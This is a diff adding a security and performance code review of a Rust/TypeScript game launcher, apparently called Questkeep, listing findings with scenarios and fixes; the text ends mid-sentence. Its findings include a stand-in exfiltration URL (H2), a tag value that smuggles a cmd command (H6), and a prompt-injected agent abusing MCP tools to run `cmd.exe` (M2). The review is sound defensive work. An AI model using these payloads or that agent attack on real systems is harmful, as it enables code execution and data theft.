@@ -1,0 +1,554 @@
+# Code review — 2026-12-10
+
+Scope: the whole repository at `9d41815` (about 100k lines of Rust and 83k lines of TypeScript),
+reviewed for security, performance and resource use (especially RAM), and code quality.
+Method: six parallel read-only reviews by area (plugin system; app shell and entry points; core;
+store integrations; UI; native code, build and CI). The findings marked **✔** were also checked
+against the code by the orchestrating reviewer. Nothing was built or run, so performance figures
+are estimates from the code paths, not measurements.
+
+## Severity scale
+
+| Severity | Meaning |
+|---|---|
+| **Critical** | Remote or zero-click compromise, or certain data loss. *None found.* |
+| **High** | A realistic path to code execution, a broken sandbox promise, a supply-chain risk to all users, or a performance problem every large library hits. |
+| **Medium** | Needs a precondition (a malicious plugin, local write access, a crafted file) or causes noticeable slowness or RAM growth in common situations. |
+| **Low** | Hardening, edge cases, small leaks, or quality issues with limited impact. |
+| **Info** | Observations and by-design trade-offs worth knowing. |
+
+## Summary
+
+| Severity | Count |
+|---|---|
+| Critical | 0 |
+| High | 6 |
+| Medium | 27 |
+| Low | 30 |
+| Info | 9 |
+
+Overall the code is in good shape. Token handling, the pipe ACL, the `qkplugin:` scheme, zip
+extraction, virtualization in the UI, listener cleanup and redaction in logs are all done
+carefully (see "Checked and sound" at the end). The weak spots form three clusters:
+
+1. **Plugin permission checks run at only one entry point** (H1, H2, M10–M15): a check exists, but
+   some paths around it skip it.
+2. **Data from outside is opened or executed without a single checked gate** (H3, M1, M2, M3, L1):
+   URIs, paths, script placeholders and SVG markup each reach a system handler or the DOM through
+   several unrelated routes.
+3. **Whole-library work for single-game changes** (H4, H5, M16–M23): snapshots, list refreshes and
+   lookups that read everything when one row changed. This is the main RAM and CPU cost on large
+   libraries.
+
+---
+
+## High
+
+### H1 ✔ Plugin folder defaults and `read` mounts skip the data-folder check
+**security · `crates/questkeep-plugins/src/manager.rs:1121-1137` (mounts), `:780` (`check_folder`)**
+
+`check_folder` refuses Questkeep's own data folder, but it runs only on folders the user picks
+(`:731`, `:771`). `load_providers` builds the mounts from `permissions.read[].path` and from
+`folder_path(folder, chosen, …)`. When the user leaves a folder blank, that means the manifest's
+`default`, and neither is checked. `protected` also does not cover the data root.
+
+- Scenario: `"folders":[{"key":"d","as":"/d","default":"%APPDATA%/<questkeep data>","write":true}]`
+  gets read-write access to the data folder. From there the plugin can:
+  - rewrite `plugins.json`;
+  - change other plugins' extension JS, which runs with the app's rights;
+  - change game scripts or `library.db`;
+  - plant `plugin-compiled/<id>/*.cwasm`, which is loaded with `unsafe Component::deserialize`
+    (`wasm.rs:699`). That means native code in the Questkeep process on the next start. The
+    SAFETY comment there assumes plugins cannot reach that folder.
+- A `read` mount of the same folder exposes the database and web-session profiles to a plugin
+  that never asked for `filesystem`.
+- Fix: one `MountPolicy::check(host_path, writable)` in `load_providers` for every mount (read,
+  chosen, default). Refuse a path that is, contains or lies inside the data root, `plugins/` or
+  `plugin-compiled/`. Write mounts must never overlap any of them.
+
+### H2 ✔ Image URLs from plugins are fetched without the plugin's host rules
+**security · `crates/questkeep-plugins/src/wasm.rs:1044`, `crates/questkeep-core/src/images/fetcher.rs:412, 1118, 1157`**
+
+`WasmProvider::images` passes `ImageCandidate::Url` through unchanged. The fetcher downloads it
+on the shared agent, with redirects followed and no host check.
+
+- Scenario: a plugin with `filesystem: read` reads a secret and returns the cover candidate
+  `https://evil.example/?d=<secret>`. That breaks the promise in DECISIONS "Plugin trust" that
+  data leaves only through `permissions.http`. It is also host-side SSRF to LAN or localhost
+  addresses.
+- Metadata, news and achievement URLs shown as `<img>` (`img-src https:`) leak the same way
+  (plausible: each field was not traced).
+- Fix: keep only URLs that pass `check_url(&sandbox.hosts, …)`. Apply the same rule to URL fields
+  in plugin metadata, or proxy them.
+
+### H3 ✔ The updater signing key is visible to every build step in the release job
+**security / supply chain · `.github/workflows/release.yml:118-120`**
+
+`TAURI_SIGNING_PRIVATE_KEY` and its password are job-level `env`. Every step can read them:
+tag-pinned third-party actions, `pnpm install`, and every `build.rs` and proc-macro of the roughly
+725 crates in the build.
+
+- Scenario: one compromised crate's build script or one re-tagged action steals the key. Its
+  owner can then sign updates that every installed Questkeep accepts.
+- Related (Medium, see M6): dry runs get the secrets from any branch (`release.yml:32-36`).
+- Fix: build without the key. Sign in a separate step or job that only runs `tauri signer sign`,
+  with the secret in that step's env. Keep the secrets in a GitHub Environment limited to `main`.
+
+### H4 ✔ Activity snapshots read the whole library for every change
+**performance / RAM · `crates/questkeep-core/src/activity/recorder.rs:39-147`, `db/games.rs:496-567`**
+
+Each recorded change takes a "before" and an "after" snapshot:
+
+- `get_entry` calls `attach_copies`, which ignores the slice it is given. It selects every
+  combined copy in the library (✔ the query has no id filter) and JSON-parses the metadata of
+  every combined game.
+- `snapshot_extras` reads all categories, all sorting names and all `launch_profiles` (with a
+  correlated subquery).
+
+This runs for a single edit, for every cover or metadata job (`record_long`), and again on the
+auto-category worker that every `GamesChanged` wakes.
+
+- Scenario: the first sync adds 5,000 games, 300 of them combined. Every cover job then means
+  2 × (all copies + about 3 MB of JSON + 3 full-table scans), and the auto-category pass repeats
+  it. Background threads keep taking the single `Mutex<Connection>` away from the UI.
+- Fix: `attach_copies(ids)` with `WHERE COALESCE(merged_into,id) IN (SELECT value FROM json_each(?))`;
+  scope `snapshot_extras` to the target entries; skip `record_group` when no auto category exists
+  (M18).
+
+### H5 ✔ Lists carry full `Game` objects, and every `gamesChanged` reloads the whole view
+**performance / RAM · `crates/questkeep-core/src/library.rs:599-606`, `db/games.rs:21-31, 402-477`, `ui/src/lib/store.ts:1207-1211, 1349-1352, 506-522`**
+
+- Core: `list_games` returns the complete `Game` for every row: description, notes, all metadata
+  lists, `field_sources`, `extra` and copies. It parses JSON for each row and makes 4 `is_file()`
+  calls per game in `resolve_images`.
+- UI: every `gamesChanged` event, even one game's new cover, does three things:
+  - re-fetches the whole open view (60 ms debounce) and swaps in new objects for every game, which
+    redoes `indexById`, all grouping and every downstream effect;
+  - re-counts every view;
+  - calls `bumpCover(ids)`, which changes `?v=` on every image of those games, so they are
+    re-requested and re-decoded even when the artwork did not change.
+- Scenario: 3,000–5,000 games while covers download (an event every few seconds). Each event
+  sends several to tens of MB of JSON over IPC, makes about 20k file stats, regroups everything,
+  and makes covers flicker. Setting the completion status of 50 games reloads 50 covers.
+- Fix:
+  - a slim `GameListItem` DTO with only what the grid and list show; the full `Game` only for the
+    details panel;
+  - upsert only the changed ids in the UI (`getGame` for `event.ids`), and refresh fully only for
+    changes that affect the filter or sort, or for large batches;
+  - an `imagesChanged` signal (or image mtimes in the DTO), so `bumpCover` runs only for real
+    artwork changes;
+  - check image files lazily.
+
+### H6 Script placeholders are passed to `cmd` without quoting
+**security · `crates/questkeep-core/src/scripts/mod.rs:942-971`, `scripts/runtimes.rs:179-181`, `scripts/variables.rs:221`**
+
+✔ `variables::expand` substitutes `{Placeholders}` into the argument string as-is, then
+`add_raw_args` passes it on. `.bat`/`.cmd` scripts run as `cmd /d /c <file> <raw args>`, so `&`,
+`|` and `"` in the values are parsed by cmd. `{Tags}`, `{GameName}` and `{Developers}` come from
+stores, IGDB and plugins; Steam tags are made by the community.
+
+- Scenario: a tag `x" & calc & "` combined with a script whose args contain `"{Tags}"` runs
+  `calc` on Play. Even without cmd, a space or quote in a name splits or injects arguments.
+- Severity: High because it turns third-party data into command execution in a feature that runs
+  automatically around launches. It needs a user script that uses that placeholder in its
+  arguments.
+- Fix: quote every expanded value for its target (MSVC argv rules, plus `^`-escaping for cmd), or
+  expand per argument into `Command::arg`. Document environment variables (`QK_*`) as the safe
+  channel.
+
+---
+
+## Medium
+
+### Execution and opening of untrusted data
+
+**M1 ✔ `open_uri` hands any string to `rundll32 url.dll,FileProtocolHandler`**
+`crates/questkeep-core/src/platform/mod.rs:48-71`
+- That handler also opens plain paths, UNC paths, `file:`, `search-ms:` and `ms-settings:`.
+  Add game checks for https first (`library.rs:2712`), but the launcher (`launcher/mod.rs:523`),
+  tools (`library/tools.rs:365`) and launcher-close (`launcher_close.rs:177`) pass store and plugin
+  data straight through.
+- Concrete sources:
+  - ✔ Battle.net `launch_uri` from `%ProgramData%\Battle.net\Agent\aggregate.json`
+    (`crates/stores/battlenet/src/lib.rs:485-487`; that folder has a history of loose ACLs, so
+    another local user could plant `file:///…/x.exe`);
+  - GOG `URLTask` links from `goggame-*.info` in the game folder
+    (`crates/stores/gog/src/install.rs:219-223`);
+  - a URI play action of `\\host\share\x.exe` runs a remote binary.
+- Fix: one scheme allowlist inside `open_uri` (store schemes, `shell:AppsFolder`, `https`,
+  `ms-settings:` where it is needed). Reject `file`, `javascript`, `vbscript`, `search-ms` and
+  strings without a scheme. In the stores, build URIs from a fixed scheme plus a validated id
+  (Battle.net: `battlenet://game/{code}` with `[a-z0-9_]`).
+
+**M2 MCP `add_game` plus `play_game` runs any program, and the tool hints say "harmless"**
+`crates/questkeep-cli/src/mcp/tools.rs:150-157, 295-309, 341-356`
+- ✔ `add_game` uses `change()`: not destructive, idempotent, closed world. Its description does not
+  say that the program will be started later.
+- A prompt-injected agent calls `add_game {executable:"cmd.exe", args:"/c …"}`, then `play_game`.
+- The hints are wrong in more places: `idempotentHint: true` on `add_game`, `create_category` and
+  `combine_games`; `openWorld: false` on `play_game`.
+- Fix: say in the description that it registers a program `play_game` will start. Fix the hints
+  with a struct of named fields instead of positional bools. Consider asking the user before the
+  first start of an entry added by the command line.
+
+**M3 Plugin SVG icons go into `innerHTML` after a denylist filter**
+`crates/questkeep-plugins/src/wasm.rs:658` (`sanitize_icon`), `ui/src/components/SourceIcon.tsx:16`
+- ✔ The filter blocks `<script`, `on*=`, `javascript:` and `<foreignObject` only. It lets through:
+  - `<style>`, which restyles the whole app, for example to hide the permission list of a later
+    install dialog;
+  - `<image href="https://…">` beacons;
+  - `<iframe srcdoc>`;
+  - entity-encoded `javascript&#58;`.
+- CSP blocks the script cases today, so it is the only line of defence there.
+- Fix: render as `<img src="data:image/svg+xml,…">`, as manifest icons already are, or sanitize
+  with DOMPurify's SVG profile (already a dependency).
+
+**M4 `qk` / `qk mcp` don't check who owns the pipe they connect to**
+`crates/questkeep-ipc/src/transport/windows.rs:126-144`
+- Pipe names are global and derived from the data path. Another local account that creates the
+  pipe first receives every request and can send made-up library data straight into an AI agent's
+  context. DECISIONS:886 covers only the server side.
+- Fix: `GetNamedPipeServerProcessId`, then compare that process's user SID with your own. Also set
+  `security_qos_flags(SECURITY_IDENTIFICATION)`.
+
+### Supply chain and CI
+
+**M5 ✔ The toolchain workflow passes every secret to a reusable workflow on `@main`**
+`.github/workflows/update-toolchain.yml:17-18`
+- `secrets: inherit` to `questkeep/workflows/...@main`, so any push to that repo's `main` gets the
+  signing key.
+- Fix: pin to a SHA and pass only the token it needs, by name.
+
+**M6 Dry-run releases get the signing secrets from any branch**
+`release.yml:32-36, 118-120`
+- The main-only guard skips dry runs, so anyone with write access can exfiltrate the key through a
+  branch with a changed `build.rs`, without review.
+- Fix: Environment branch rule, or pass the secrets only when `github.ref == 'refs/heads/main'`.
+
+**M7 Actions are pinned by tag, not by SHA**
+All workflows
+- `checkout`, `upload-artifact`, `download-artifact`, `setup-dev-drive`, `mise-action`,
+  `rust-cache`.
+- Fix: pin full SHAs with a `# vX` comment and let Renovate or Dependabot bump them.
+
+**M8 `GH_TOKEN` (contents: write) is job-level during `pnpm install`**
+`release.yml:222-228`
+- Lifecycle scripts are blocked by pnpm 12 and `@questkeep/changeset` is exempt from the 2-day
+  rule, which narrows this.
+- Fix: set `GH_TOKEN` only on the `gh release` step.
+
+### Plugin sandbox
+
+**M9 The `sqlite-query` host function has no time or byte budget**
+`crates/questkeep-store-api/src/sqlite.rs:77-129`
+- Epoch interruption cannot stop host code. A recursive CTE runs forever and holds the store's
+  slot mutex, so every later call to that store hangs. `randomblob(1e9)` becomes a 2 GB hex
+  string.
+- Fix: `progress_handler` with the call's deadline, `set_limit(SQLITE_LIMIT_LENGTH)`, and a cap on
+  response bytes.
+
+**M10 ✔ `read_foreign` copies the whole database on any error**
+`crates/questkeep-store-api/src/sqlite.rs:18-31`
+- The copy fallback should be for locks only. It also happens on "no such table", syntax errors,
+  the row cap, and on purpose through plugin SQL.
+- Scenario: after a GOG Galaxy schema change, every scan copies `galaxy-2.0.db` (it can be
+  hundreds of MB) twice, then fails anyway.
+- Fix: fall back only on `SQLITE_BUSY`, `LOCKED`, `CANTOPEN` and `READONLY`, and cap the size of
+  the copy.
+
+**M11 WASM resource limits cover one linear memory only**
+`wasm.rs:1069`
+- Only `.memory_size(256 MB)` is set. The `StoreLimits` defaults allow 10,000 memories and tables
+  and unlimited table elements.
+- Fix: also set `.memories`, `.tables`, `.table_elements` and `.instances`.
+
+**M12 DNS rebinding and private addresses on declared hosts**
+`wasm.rs:616` (`check_url`)
+- Only the host name is checked. `api.evil.com` can resolve to `127.0.0.1` or `192.168.x.x`, and
+  IP literals such as `169.254.169.254` are accepted as rules.
+- Fix: a resolver that rejects loopback, private and link-local results unless the rule names
+  them, and point out IP rules in the install dialog.
+
+**M13 A local install takes over an existing plugin id**
+`manager.rs:470`
+- The new copy inherits:
+  - `plugin-data/<id>`;
+  - the keyring entries `plugin/<id>/*`;
+  - folders already approved, including writable ones.
+- Folder installs make no backup.
+- Fix: warn explicitly ("replaces X from the registry"), and ask again before carrying over
+  writable folders or secrets.
+
+**M14 Writable folder mounts are not protected for play actions**
+`wasm.rs:266`, `manager.rs:1160`
+- A plugin can write `x.exe` into its writable folder and report it as the game. DECISIONS names
+  this risk for `/data` only.
+- Fix: add writable mounts to `protected`. Play actions remain arbitrary programs by design.
+
+**M15 Theme CSS can restyle security UI and send beacons** *(by design per DECISIONS)*
+- A theme-only plugin can hide the unreviewed warning and the permissions in the install dialog,
+  and call home through `url()` on every start.
+- Fix: draw install and permission dialogs with the default theme forced (or in a shadow root).
+  Limit theme `url()` to `qkplugin:` and `data:`.
+
+### Core performance, RAM and correctness
+
+**M16 Launch is check-then-act: a double start replaces the session**
+`crates/questkeep-core/src/launcher/mod.rs:296-347, 389-430`
+- A double-click, or the tray and `qk play` at the same moment, starts two processes. The second
+  `insert` drops the first session's `stop` sender, so the first tracker thinks the app is
+  shutting down and skips post scripts and launcher closing.
+- Fix: reserve the id in `active` under the lock before `start_game`.
+
+**M17 ✔ Missing index for session queries and cascades**
+`db/migrations.rs:43`; `db/sessions.rs:159-161, 275-277`, `db/playtime.rs:77`
+- `play_sessions` has only a partial index for open sessions, so per-game history, the
+  `last_played` recompute and the `ON DELETE CASCADE` scan the whole table.
+- Scenario: removing 1,000 games with 50,000 sessions means about 50M row visits.
+  `duplicate_dismissals(other_id)` is also unindexed.
+- Fix: a migration with `CREATE INDEX … ON play_sessions (game_id, ended_at)` and an index on
+  `duplicate_dismissals(other_id)`.
+
+**M18 Auto categories: O(n×m) string comparisons, and a snapshot even with no auto category**
+`db/categories.rs:391-393`, `auto_categories.rs:42`
+- `ids.iter().any(|id| id.to_string() == game)`: 5,000 × 3,000 is about 15M allocations per
+  category.
+- Fix: build a `HashSet` once, and return early when no category has an `auto_filter`.
+
+**M19 `resolve_all` holds every entry's parsed metadata in memory**
+`db/metadata.rs:203-219`
+- Two queries per entry, everything kept until written, inside `record_batch`, and run
+  synchronously in `save_settings` when the metadata priority changes.
+- Scenario: about 150 MB at the peak for 5,000 games × 3 sources.
+- Fix: process in chunks of about 200 entries per transaction.
+
+**M20 `category_ids` is a correlated subquery over a UNION view** *(plausible)*
+`db/games.rs:30`, `db/migrations.rs:205-214`
+- `COALESCE(g.merged_into, g.id) = ?` can't use an index, so it probably scans `game_tags` per
+  listed game.
+- Fix: confirm with `EXPLAIN QUERY PLAN`. Then use one grouped query merged in Rust, or a
+  materialized `entry_id` column.
+
+**M21 `VACUUM INTO` holds the only connection mutex**
+`db/mod.rs:89-95`, `backup.rs:354`
+- A backup blocks the UI, trackers and fetchers for seconds on a large database.
+- Fix: back up through a second read-only connection (WAL allows it).
+
+**M22 `save_game_edits` is 5–8 writes without a transaction**
+`library/edit.rs:136-161`, `store_user_image:225-249`
+- A failure halfway leaves the edit half saved.
+- Fix: a `Database::transaction(|tx| …)` helper, with db functions taking `&Connection`.
+
+**M23 `find_store_game` loads every game of the store to find one**
+`library.rs:610-628`
+- A `UNIQUE (source, source_game_id)` index already exists.
+- Fix: a direct `SELECT`.
+
+**M24 Image decoding: the memory limit doesn't cover the copies after decoding**
+`crates/questkeep-imaging/src/lib.rs:57-63, 98-106, 159-165, 185-186`
+- `max_alloc` limits the decoder's buffer only. After it:
+  - `into_rgba8()` (up to 4×),
+  - `crop_imm().to_image()`,
+  - and the clone in `resize_straight_alpha` follow.
+- Scenario: a 60 KB 1-bit 8192×8192 PNG from a site-icon or cover URL peaks around 800 MB, and
+  several fetcher threads can do this at once.
+- Fix: check `w×h×4` against a budget before decoding, lower the size limit for icons, and resize
+  in place or from a view.
+
+### UI correctness and performance
+
+**M25 Resource sources are fresh tuples, so they refetch on every list refresh**
+`components/DetailsPanel.tsx:489-504`, `components/RecentActivityCard.tsx:34-41`
+- The comparison is `===`, so every new `props.game` triggers a refetch. That is about 5 IPC calls
+  for the open game page each refresh. RecentActivityCard reloads on every `activityAdded` for any
+  game.
+- Fix: key on primitive strings, or give the memo an explicit `equals`.
+
+**M26 The `query` memo has no `equals`, so unrelated changes reset the list**
+`lib/store.ts:314`, `GameList.tsx:163-174`, `GameGrid.tsx:183-194`, history effect `store.ts:958`
+- Resizing a column (on each pointermove), or renaming or arranging views, jumps the list to the
+  top and rewrites the current history step.
+- Fix: compare with `sameFilters` plus sort, descending and search.
+
+**M27 `createResource` fetchers without error handling, and no `ErrorBoundary`**
+`StatisticsPage.tsx:143, 596`, `DuplicatesDialog.tsx:23`, `AppsLauncher.tsx:39`, `CombinePicker.tsx:41`, `GroupMergeDialog.tsx:54`
+- Reading an errored resource throws during render.
+- Fix: catch in the fetcher or read `.error`, and add an `ErrorBoundary` around pages and dialogs.
+
+*(Script output: `lib/scriptRun.ts:67-85` copies and re-sums the whole output for every line,
+O(n²) per run; it stutters around 10k lines. Keep a running total and batch per frame. Counted as
+Low, L20.)*
+
+---
+
+## Low
+
+### Security / hardening
+- **L1** "Open install folder" and "Open manual" open data-derived paths with the system handler,
+  which also runs `.exe`, `.bat` and `.lnk`. `commands.rs:880-920`, `cli_server.rs:289-298`,
+  `core/manual.rs:50`. Fix: open the install folder only if `is_dir()`; for manuals, allow only
+  document extensions.
+- **L2** The elevated MSI update can be swapped in `%TEMP%` during the 60 s before it runs.
+  `src-tauri/src/updates.rs:337-359, 428-431`. Fix: write the SHA-256 into the script and check
+  it with `Get-FileHash` before `Start-Process`.
+- **L3** Heroic and Epic pass app names from `installed.json` unquoted into Legendary arguments
+  (`launch {app_name}`). `stores/heroic/src/lib.rs:148-151`, `stores/epic/src/lib.rs:844-845`.
+  Fix: validate against `[A-Za-z0-9_-]`.
+- **L4** The VDF parser recurses with no depth limit, so a crafted `localconfig.vdf` overflows the
+  stack. `stores/steam/src/vdf.rs:223-251`. Fix: `MAX_DEPTH`, as `meta/blob.rs` does.
+- **L5** The Amazon login capture prefix `https://www.amazon.com` has no trailing `/`, so it also
+  matches `amazon.com.evil.example` (PKCE limits the impact). `stores/amazon/src/account.rs:43,
+  63-69`. Fix: compare the parsed host.
+- **L6** Amazon gets the raw `MachineGuid` as `device_serial` (privacy).
+  `stores/amazon/src/account.rs:272-290`. Fix: send a salted hash.
+- **L7** `read_script_file` reads any path, and with `connect-src https:` any script in the main
+  webview can send it anywhere. `commands.rs:2093`. Fix: accept only the path the dialog returned,
+  and narrow `connect-src`.
+- **L8** Processes are ended by PID, which can be reused. `core/platform/close.rs:43-62`. Fix:
+  terminate through the `ProcessRef` handle.
+- **L9** The YouTube iframe has no `sandbox` attribute. `TrailerCard.tsx:133`.
+- **L10** Store image URLs are accepted over plain `http://` (GOG, Epic, Steam, Amazon), while
+  Battle.net and Meta require https.
+
+### Resources / performance
+- **L11** A stalled `qk watch` client: every event is still cloned into its unbounded channel.
+  `cli_server.rs:74-92, 180-198`. Fix: `sync_channel` plus `try_send`.
+- **L12** The pipe server accepts 256 MiB request lines, has no connection cap, and gives no
+  timeout before `hello`. `ipc/transport/mod.rs:23`, `cli_server.rs:53, 103`.
+- **L13** Each Add game option click starts its own 10-minute polling thread.
+  `commands.rs:451-464`.
+- **L14** The tracker writes a heartbeat every 2 s (the watcher every 30 s).
+  `launcher/mod.rs:724`.
+- **L15** `settings()` re-reads and parses `settings.json` at 41 call sites, and the
+  read-modify-write pairs can lose updates. `settings.rs:587-643`. Fix: a cached `RwLock` and
+  updates through a closure.
+- **L16** `scan_categories` runs inside `record_all`, so a plugin's HTTP blocks user edits.
+  `library.rs:1849, 1903`.
+- **L17** Small items:
+  - `tx.execute` inside loops in `upsert_imported`; use `prepare_cached`;
+  - dynamic SQL evicts the 16-slot statement cache;
+  - one `GameRemoved` event per id;
+  - `Launcher.active` is never pruned;
+  - the achievements cache is never cleaned up.
+- **L18** `LoginSetup::new` leaks up to 512 KB with `Box::leak` on every plugin load, and "Watch
+  source" leaks on each save. `plugins/access.rs:105, 155`.
+- **L19** Plugin stores stay instantiated with grown memory for the whole session. The plugin
+  clock ticks 10×/s forever, and the slot mutex is held through a 120 s scan. `wasm.rs:139`.
+- **L20** Script output is O(n²) per run. `ui/src/lib/scriptRun.ts:67-85`.
+- **L21** Fetching full games just to count or slice them:
+  - ScriptDialog hint, CommandBar recents and search, GamePicker, CombinePicker.
+  - Fix: `countGames`, and a `limit` in `GameQuery`.
+- **L22** `plainGroups` is eager, and `<For>` over `allGroups` rebuilds every group row on refresh.
+  `store.ts:370`, `GroupList.tsx:91`.
+- **L23** UI module copies and per-plugin `queues` maps are never freed on plugin reload.
+  `extensions/host.ts:62`, `pluginThemes.ts:344`.
+- **L24** Steam: a new `ureq::Agent` per request, a global mutex held across network calls, and no
+  negative cache. Xbox: XSTS re-minted for each achievements call. Battle.net: `read_busy` retries
+  `NotFound`. `steam/src/web.rs:32, 209-229, 280-300`, `xbox/src/account.rs:604-616`,
+  `battlenet/src/lib.rs:288-299`.
+
+### Correctness / quality
+- **L25** `apply_pending_restore` is not crash-safe when it runs again, and can delete the
+  restored data. `backup.rs:486-591`. Fix: a step journal; never clear `replaced/` unless the last
+  swap finished.
+- **L26** Two quick tray clicks can open two popups (`OPEN` is set late).
+  `tray-popup/src/window.rs:116-157, 307-309`.
+- **L27** Native-code hygiene:
+  - COM is initialized per menu icon and never uninitialized (`tray-popup/src/render.rs:308`);
+  - uxtheme is loaded by ordinal with no version gate (`window.rs:1137-1176`);
+  - a panic in the window procedure aborts the app (`window.rs:700`);
+  - `unsafe` blocks without SAFETY comments (`core/platform/shortcut.rs:364-430`).
+- **L28** ✔ The NSIS PATH hook breaks on an apostrophe in the install path.
+  `src-tauri/windows/hooks.nsh:11`. `updates.rs:421` already has the right `quote()`.
+- **L29** Smaller bugs:
+  - ✔ `sweep.mjs` cleans `target/agent`, but the hidden instance builds into `target/hidden`
+    (also in AGENTS.md);
+  - CI builds don't use `--locked`;
+  - one failed Epic catalog batch aborts the whole owned scan (`epic/src/account.rs:280-287`);
+  - `split_path` drops any first segment starting with `@` (`plugin_files.rs:63`);
+  - `websearch.rs:138` runs its second replace over the already-inserted query;
+  - `store_compiled` deletes by prefix, so it can delete another file's cache.
+- **L30** Duplication and size:
+  - five copies of percent-encoding (`auth::url_encode` exists);
+  - a copied `http_agent` in GOG;
+  - `plausible_amazon_code` duplicates `auth::plausible_code`;
+  - `SteamAccount` repeats `WebAccount`;
+  - two hand-written protobuf readers;
+  - drag-to-reorder copied four times, without `pointercancel`;
+  - very large files: `library.rs` (4,660 lines), `images/fetcher.rs` (2,066), `store.ts` (2,010),
+    `EditGameDialog.tsx` (1,571), `DetailsPanel.tsx` (1,415).
+
+## Info
+- **I1** Plugin JavaScript has full `invoke()` and the app's rights (by design, warned in the UI).
+  CSP and HTML sanitizing are therefore the real boundary for everything in the main webview.
+- **I2** Start links run installed entries without asking (by design: the browser asks first, and
+  a UUID is needed).
+- **I3** Signing out never revokes tokens or the Amazon device registration at the store.
+- **I4** `AccountSession::refresh_locked` holds the session mutex during a network call of up to
+  30 s (intentional; `status()` waits meanwhile).
+- **I5** The release profile keeps no PDB, so crash dumps can't be symbolized. Consider shipping
+  the PDB as a release artifact.
+- **I6** The installers have no Authenticode signature, so SmartScreen warns on install.
+- **I7** Duplicate dependency versions (3× `zbus` on Linux, 5× `windows-sys`), mostly forced by
+  upstream crates.
+- **I8** User theme CSS can leave its scope with escaped braces (`userThemes.ts:196`; harmless,
+  since only the active theme is in the page). `plugin_id("user--x")` gives an invalid id
+  (`user_themes.rs:162`).
+- **I9** The Unix socket claim has small races between two starts
+  (`ipc/transport/unix.rs:25-52`).
+
+---
+
+## Recurring patterns → candidate conventions
+
+These came up in more than one area. Each could become a rule in `AGENTS.md` and, where possible,
+a lint in `pnpm check`.
+
+| # | Pattern | Findings | Convention | Enforcement |
+|---|---|---|---|---|
+| 1 | Data opened or run by a system handler without one checked gate | H6, M1, M2, L1, L3 | All URIs, paths and launch targets go through one checked helper per kind (`open_uri` with a scheme allowlist; `PlayAction::uri` built from scheme + validated id; placeholders expanded per argument). | clippy `disallowed-methods` in `clippy.toml` for `tauri_plugin_opener::…::open_path`/`open_url`, `platform::open_uri` and `Command::raw_arg` outside the helper module |
+| 2 | A permission is checked at one entry point only | H1, H2, M14 | Every plugin mount and URL goes through one policy type (`MountPolicy`, `PluginUrl` newtype built only through `check_url`). | Type system: constructors private to the policy module |
+| 3 | Data spliced into another language by string replacement | H6, L28, L29 (websearch) | Never build code (PowerShell, cmd, JS, SQL) by `format!` or `replace`; pass data as arguments, environment variables or a tested quoting helper (`updates.rs::quote`). | Review rule; grep check for `.replace("__` in `pnpm check` |
+| 4 | `innerHTML` with outside markup | M3 | Only one `SafeSvg` component may set `innerHTML`, and it sanitizes. | oxlint `no-restricted-syntax` on JSX `innerHTML`, with an allow-list |
+| 5 | Whole-table helpers used for single rows | H4, H5, M23, L21 | DB reads take an id set; a function that reads everything says so in its name (`*_all`). Lists use a slim DTO. | Review rule |
+| 6 | Multi-step writes without a transaction | M22, L15 | More than one mutating DB call per user action runs in `Database::transaction`. | Review rule plus the helper |
+| 7 | I/O or long work while holding the DB lock or recording turn | M21, L16, L24 | No network or file copies inside `conn()` scopes or `record_*` closures. | Debug assertion in `conn()` that warns when the guard is held for more than 100 ms |
+| 8 | New FK columns without indexes | M17 | Every `REFERENCES` child column gets an index. | Migration test using `pragma_foreign_key_list` and `pragma_index_list` |
+| 9 | Unbounded inputs: no byte, depth or time budget | M9, M10, M24, L4, L11, L12 | Every parser has `MAX_DEPTH`; every host function and download has a deadline and a byte cap; channels are bounded. | `disallowed-methods = ["std::sync::mpsc::channel"]`; fuzz tests for parsers |
+| 10 | Fallback or retry on "any error" | M10, L24 | Match the error kind before retrying or falling back. | Review rule |
+| 11 | Solid reactivity with fresh objects | M25, M26 | Resource sources and `on()` keys are primitives, or memos get an explicit `equals`. | Custom grep check for `createResource(() => [` and `({` |
+| 12 | Resources without error handling | M27 | Every fetcher catches or the component reads `.error`; an app-level `ErrorBoundary`. | `safeResource` helper |
+| 13 | Unsafe without justification, raw init/teardown pairs, panicking FFI callbacks | L27 | RAII guards (`Com`, `Library`, `OwnedHandle`); `catch_unwind` in every `extern "system"` body. | clippy `undocumented_unsafe_blocks`, `multiple_unsafe_ops_per_block`; `disallowed-methods` on `CoInitializeEx`, `LoadLibraryW`, `CloseHandle` outside guards |
+| 14 | Secrets and actions in CI | H3, M5–M8 | Step-scoped secrets, Environments with branch rules, SHA pins, no `secrets: inherit`. | `zizmor` or `actionlint` in CI |
+| 15 | Duplicated helpers across stores | L30 | Shared helpers live in `questkeep-store-api` (encoding, HTTP agent, code checks, https-only image URLs). | `disallowed-methods` on `ureq::Agent::config_builder` outside store-api |
+| 16 | `Box::leak` for convenience | L18 | No leaking outside startup statics. | `disallowed-methods = ["std::boxed::Box::leak"]` |
+
+## Checked and sound
+
+- **Store auth:** tokens live in the keyring only (refresh token, id, name), and access tokens stay
+  in memory. Secrets are redacted in `Debug` impls and logs. Every HTTP client has a timeout, and
+  TLS verification is never disabled. ureq caps bodies and drops auth headers on redirect. Capture
+  matching is strict, PKCE uses OS randomness, and paged APIs have caps and loop detection.
+- **Foreign databases:** opened read-only, and copies go to fresh temp folders. The Steam
+  collections writer backs up first and replaces the file atomically.
+- **Pipe:** a protected DACL (user and SYSTEM only, no AppContainer), `PIPE_REJECT_REMOTE_CLIENTS`
+  and `FILE_FLAG_FIRST_PIPE_INSTANCE`. The Unix socket is 0600.
+- **Links:** `questkeep://` takes strict UUIDs, rejects unknown actions, and cannot uninstall or
+  install.
+- **Sign-in windows:** https only with a domain allowlist; remote origins get no IPC.
+- **`qkplugin:` scheme:** main window only, enabled plugins only, canonicalized paths, `nosniff`.
+- **Plugin install:** zip slip and symlinks are handled, the size budget counts real bytes, and
+  staging, commit and rollback work. The id regex is applied everywhere. WASI gets no env, stdio or
+  sockets. Plugin HTTP has redirects off, a 16 MB cap and a 20 s timeout. Epoch deadlines work.
+- **Core:** downloads are capped at 20 MB with magic-byte checks, and cover file names are
+  UUID-based. Migrations are append-only with a copy first. Open sessions are recovered at start.
+  The process probe refreshes only what it needs. The event bus uses weak references, and the
+  caches have TTLs or caps.
+- **UI:** grid, list and details views are virtualized. Every observer and listener is cleaned
+  up. Stale responses are dropped. Markdown goes through DOMPurify. Links are limited to
+  http(s)/mailto/tel. The AGENTS.md UI rules (no `title` tooltips, no literal colors) are kept.
+- **Native code:** handles are released by guards on every path. The tray popup's Direct2D
